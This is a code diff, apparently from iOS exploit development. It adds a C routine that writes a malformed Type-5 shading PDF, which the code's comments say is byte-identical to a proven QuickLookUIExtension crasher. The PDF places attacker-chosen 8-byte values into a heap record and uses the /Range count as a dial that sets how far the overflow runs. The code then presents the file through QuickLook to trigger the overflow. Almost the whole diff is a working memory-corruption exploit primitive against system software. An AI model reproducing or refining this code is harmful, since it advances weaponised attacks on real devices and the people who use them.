@@ -77,17 +77,72 @@ static int envInt(const char *key, int dflt) {
 }
 @end
 
+// The vertex stream of the PROVEN crasher (crash_shading_type5.pdf, 36 bytes,
+// 2 vertices x (x:32b y:32b colour:8b) with VerticesPerRow 2).  Replicated
+// byte-for-byte: the only thing this file changes is the /C0 literals.
+static const unsigned char kQLVerts[36] = {
+    0x10,0x00,0x00,0x00, 0x10,0x00,0x00,0x00, 0x00,0x20,0x00,0x00,
+    0x00,0x10,0x00,0x00, 0x00,0x00,0x10,0x00, 0x00,0x20,0x00,0x00,
+    0x00,0x00,0x20,0x00, 0x00,0x20,0x00,0x00, 0x00,0x00,0x0a,0x00
+};
+
+// Build a Type-5 lattice PDF whose structure is byte-identical to the proven
+// QuickLookUIExtension crasher, differing ONLY in the /C0 literals: each is
+// "%.17g" of the double whose IEEE-754 bits are AIM, so CGFunctionEvaluate
+// stores exactly those 8 bytes per component into the per-vertex record.
+//
+// R (the /Range dimension) is the aim dial: nc is 1 (/DeviceGray), so any R > 1
+// overflows the record's colour area.  The proven crasher uses R = 136.
+static int write_ql_aimed(const char *path, uint64_t bits, int ncomp) {
+    if (ncomp < 2) ncomp = 2;
+    if (ncomp > 4096) ncomp = 4096;
+    FILE *f = fopen(path, "wb");
+    if (!f) return -1;
+    long off[8] = {0};
+
+    fprintf(f, "%%PDF-1.7\n%%\xe2\xe3\xcf\xd3\n");
+    off[1] = ftell(f);
+    fprintf(f, "1 0 obj\n<< /Type /Catalog /Pages 2 0 R >>\nendobj\n");
+    off[2] = ftell(f);
+    fprintf(f, "2 0 obj\n<< /Type /Pages /Kids [3 0 R] /Count 1 >>\nendobj\n");
+    off[3] = ftell(f);
+    fprintf(f, "3 0 obj\n<< /Type /Page /Parent 2 0 R /MediaBox [0 0 200 200] "
+               "/Resources << /Shading << /Sh1 5 0 R >> >> /Contents 4 0 R >>\nendobj\n");
+    off[4] = ftell(f);
+    fprintf(f, "4 0 obj\n<< /Length 8 >>\nstream\n /Sh1 sh\nendstream\nendobj\n");
+    off[5] = ftell(f);
+    fprintf(f, "5 0 obj\n<< /ShadingType 5 /ColorSpace /DeviceGray "
+               "/BitsPerCoordinate 32 /BitsPerComponent 8 /VerticesPerRow 2 "
+               "/Decode [0 200 0 200 0 1] /Function 6 0 R /Length 36 >>\nstream\n");
+    fwrite(kQLVerts, 1, sizeof kQLVerts, f);
+    fprintf(f, "\nendstream\nendobj\n");
+    off[6] = ftell(f);
+    double d; memcpy(&d, &bits, 8);
+    fprintf(f, "6 0 obj\n<< /FunctionType 2 /Domain [0 1] /N 1 /C0 [");
+    for (int i = 0; i < ncomp; i++) fprintf(f, "%s%.17g", i ? " " : "", d);
+    fprintf(f, "] /C1 [");
+    for (int i = 0; i < ncomp; i++) fprintf(f, "%s1.0", i ? " " : "");
+    fprintf(f, "] /Range [");
+    for (int i = 0; i < ncomp; i++) fprintf(f, "%s0 1", i ? " " : "");
+    fprintf(f, "] >>\nendobj\n");
+    long xref = ftell(f);
+    fprintf(f, "xref\n0 7\n0000000000 65535 f \n");
+    for (int i = 1; i <= 6; i++) fprintf(f, "%010ld 00000 n \n", off[i]);
+    fprintf(f, "trailer\n<< /Size 7 /Root 1 0 R >>\nstartxref\n%ld\n%%%%EOF\n", xref);
+    fclose(f);
+    return 0;
+}
+
 NSString *ModAimViaQuickLook(void) {
     NSMutableString *out = [NSMutableString string];
     uint64_t aim  = envHex("AIM",  0x0000414142434445ULL);
-    int      nout = envInt("NOUT", 2816);
-    int      vpr  = envInt("VPR",  64);
-    int      rows = envInt("ROWS", 2);
+    int      ncomp = envInt("R", 136);   // the /Range dimension = the aim dial
 
     [out appendString:@"aimed Type-5 write, rendered by QuickLookUIExtension\n"];
     [out appendString:[NSString stringWithFormat:
-        @"  AIM  = 0x%016llx\n  NOUT = %d (aim dial)\n  VPR  = %d\n  ROWS = %d\n",
-        (unsigned long long)aim, nout, vpr, rows]];
+        @"  AIM = 0x%016llx\n  R   = %d (aim dial; nc = 1 for /DeviceGray)\n",
+        (unsigned long long)aim, ncomp]];
+    [out appendString:@"structure: byte-identical to the proven crasher, /C0 literals replaced\n"];
 
     NSString *docs = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory,
                                                           NSUserDomainMask, YES) firstObject];
@@ -95,11 +150,9 @@ NSString *ModAimViaQuickLook(void) {
     NSFileManager *fm = [NSFileManager defaultManager];
     [fm removeItemAtPath:dst error:nil];
 
-    // The literal is "%.17g" of the double whose bits are AIM, so the store puts
-    // exactly those 8 bytes into the record array.
-    int rc = write_pdf4(dst.fileSystemRepresentation, aim, nout, vpr, rows);
+    int rc = write_ql_aimed(dst.fileSystemRepresentation, aim, ncomp);
     if (rc != 0) {
-        [out appendString:[NSString stringWithFormat:@"write_pdf4 rc=%d\n", rc]];
+        [out appendString:[NSString stringWithFormat:@"write_ql_aimed rc=%d\n", rc]];
         return out;
     }
     unsigned long long sz = [fm attributesOfItemAtPath:dst error:nil].fileSize;
@@ -118,8 +171,8 @@ NSString *ModAimViaQuickLook(void) {
             ql.modalPresentationStyle = UIModalPresentationFullScreen;
             [host presentViewController:ql animated:YES completion:^{
                 AvePost([NSString stringWithFormat:
-                    @"AIMQL: presented AIM=0x%016llx NOUT=%d - QuickLookUIExtension is overflowing with it",
-                    (unsigned long long)aim, nout]);
+                    @"AIMQL: presented AIM=0x%016llx R=%d - QuickLookUIExtension is overflowing with it",
+                    (unsigned long long)aim, ncomp]);
             }];
         } @catch (NSException *e) {
             AvePost([NSString stringWithFormat:@"AIMQL threw: %@ / %@", e.name, e.reason]);
